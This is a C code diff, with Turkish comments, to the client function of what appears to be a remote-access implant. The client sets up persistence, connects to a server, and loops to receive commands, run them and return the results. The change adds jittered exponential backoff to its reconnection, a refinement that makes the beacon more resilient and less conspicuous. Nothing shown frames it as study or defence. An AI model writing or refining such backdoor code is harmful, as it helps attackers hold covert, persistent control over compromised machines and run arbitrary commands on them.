@@ -40,7 +40,11 @@ int start_client(const char *host, uint16_t port)
     } else {
         LOG_WARN("Kalicilik kurulamadi veya zaten kurulu.");
     }
+    int attempt = 0;
+    unsigned int current_delay = 3000;
 
+
+   
     while(1) {
         /* 1. Server'a bağlan */
         net_conn_t conn;
@@ -50,8 +54,14 @@ int start_client(const char *host, uint16_t port)
         sttus = net_connect(&conn, host, port);
 
         if(sttus!= NET_SUCCESS){
-           LOG_ERROR("Server'a baglanilamadi. 5 saniye sonra tekrar denenecek...");
-           platform_sleep_ms(platform_get_jitter_ms(5000)); /* 5 saniye aralıklarla tekrar bağlantı deneyecek */
+           LOG_ERROR("Server'a baglanilamadi. %d ms sonra tekrar denenecek...", current_delay);
+           platform_sleep_ms(platform_get_jitter_ms(current_delay)); 
+
+           current_delay *=2;
+           if(current_delay >300000){
+            current_delay = 300000;
+           }
+           attempt++;
            continue;
         }
 
@@ -64,6 +74,10 @@ int start_client(const char *host, uint16_t port)
             platform_sleep_ms(platform_get_jitter_ms(3000));
             continue;
         }
+
+        /* Baglanti basarili oldu, bekleme surelerini sifirla */
+        current_delay = 3000;
+        attempt = 0;
 
         /* 2. Ana döngü: komut al → çalıştır → sonucu gönder */
         char cmd_buffer[BUFFER_SIZE];
@@ -119,8 +133,10 @@ int start_client(const char *host, uint16_t port)
 
         /* 3. Temizlik */
         net_close_connection(&conn);
-        LOG_WARN("Baglanti koptu! Yeniden baglanmaya calisiliyor...");
-        platform_sleep_ms(platform_get_jitter_ms(3000)); /* 3 saniye aralıklarla tekrar bağlantı deneyecek */
     }
     return 0;
+
+
+
+
 }
